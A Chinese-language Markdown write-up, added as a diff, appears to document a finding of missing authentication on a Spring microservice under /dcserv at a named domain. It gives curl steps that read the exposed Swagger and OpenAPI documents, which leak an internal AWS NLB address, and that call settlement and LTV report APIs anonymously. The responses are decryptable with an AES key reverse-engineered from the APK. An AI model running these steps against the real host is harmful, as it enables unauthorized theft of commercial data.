@@ -1,0 +1,66 @@
+## 原理
+Spring 业务域反代在 /dcserv 上下文后挂着一套 oevent-tracking-service 微服务，springdoc/Swagger UI/knife4j 文档面和业务 API 均未挂任何鉴权层：文档可匿名全量读取（泄露内部 AWS NLB 后端地址），报表/埋点 API 请求直达业务代码（响应为业务参数校验错误或加密数据体，而非 401/403），证明没有网关级鉴权。
+
+## 前置条件
+- 无需任何账号/Cookie/Token/签名，纯匿名外网可达。
+- 三个互为镜像的域名任选其一（/dcserv 上下文行为一致）。
+- 本机有 HTTP 代理时建议 curl 加 `--noproxy '*'`，避免回包被改写。
+- 响应体为 Base64 AES 密文；要解密业务数据需先拿到 AES 密钥（本案例密钥来自 APK 逆向提取的内置密钥，见关联 fact 7339）。
+
+## 复现步骤与判据
+
+1) Swagger UI 入口（302 跳转不带上下文前缀是 springdoc 配置缺陷，直接访问带前缀的路径即可）：
+```
+curl -sk -i https://eqqm.dmmviheuuf.vip/dcserv/swagger-ui.html
+→ 302 Location: https://eqqm.dmmviheuuf.vip/swagger-ui/index.html
+curl -sk https://eqqm.dmmviheuuf.vip/dcserv/swagger-ui/index.html
+→ 200, <title>Swagger UI</title>
+```
+
+2) OpenAPI 文档全量暴露（核心判据）：
+```
+curl -sk https://eqqm.dmmviheuuf.vip/dcserv/v3/api-docs -o apidocs.json
+→ 200, ~57800B application/json
+openapi: 3.1.0, title: "api接口模块 API"（oevent-tracking-service 微服务接口文档）
+约 30 条业务路径 + 70 个 schema；servers.url 泄露内部 AWS NLB：
+http://report-api-nlb-57c3fca0ca564af9.elb.ap-southeast-1.amazonaws.com
+```
+
+3) knife4j 壳页：
+```
+curl -sk -o /dev/null -w '%{http_code} %{size_download}\n' https://eqqm.dmmviheuuf.vip/dcserv/doc.html
+→ 200（壳页，js 版本如 4.5.0）
+```
+
+4) 业务 API 无鉴权验证（三连，逐层证明请求打到业务代码而非鉴权层）：
+```
+# a. 健康接口直接回 token：
+curl -sk https://eqqm.dmmviheuuf.vip/dcserv/api/health
+→ 200, 102B 密文 token
+
+# b. 结算明细导出：参数校验逐层推进（channelCode → startTime → 事件）：
+curl -sk 'https://eqqm.dmmviheuuf.vip/dcserv/api/eventTracking/exportSettlementDetail?arg0=advtest'
+→ 200 {"data":null,"code":1001,"msg":"startTime不能为空"}
+
+# c. LTV 报表匿名返回加密业务数据体：
+curl -sk -X POST https://eqqm.dmmviheuuf.vip/dcserv/api/user/ltv/getChannelLtvList \
+  -H 'Content-Type: application/json' -d '{"pageNum":1,"pageSize":10}'
+→ 200, Base64 密文响应体（持 APK 内置 AES 密钥即可解密得到渠道结算/LTV 数据）
+```
+
+5) 附带阳性/阴性边界（节省后手时间）：
+- 同上下文 `/dcserv/api/event/adStat/appId/list` 也返回 200+加密数据体。
+- 根路径 `/` 全被 nginx SPA 兜底吞掉，非 /dcserv 前缀的路径探测结果不可信。
+- actuator 全家、druid、jolokia、h2-console 矩阵全阴性（被反代/SPA 兜底），不必再打。
+
+## 判定成立的依据
+- 文档接口匿名可读 + servers 泄露内网基础设施；
+- 业务接口匿名请求收到的是业务层响应（token 回显、参数校验错误、加密数据体），全程无 401/403；
+- 无鉴权调用的是结算明细导出、渠道 LTV 列表等商业敏感数据接口，持 AES 密钥即可拉取。
+
+## 失败/误判常见原因
+- 忘带 /dcserv 前缀：根域全是 SPA 兜底，会拿到前端壳页误判"无该组件"。
+- swagger-ui.html 的 302 Location 不带前缀，误以为暴露不存在——要直接请求 /dcserv/swagger-ui/index.html。
+- 本机代理改写回包导致拿到代理错误页：curl 加 --noproxy '*'。
+- knife4j doc.html 只回壳页但无 js/接口数据：可能是前端资源缺失而非接口关闭，以 /dcserv/v3/api-docs 的实际响应为准。
+- 响应密文解不开：确认用的是 APK 内置 AES 密钥体系（密钥不匹配会得到乱码而非鉴权拒绝）。
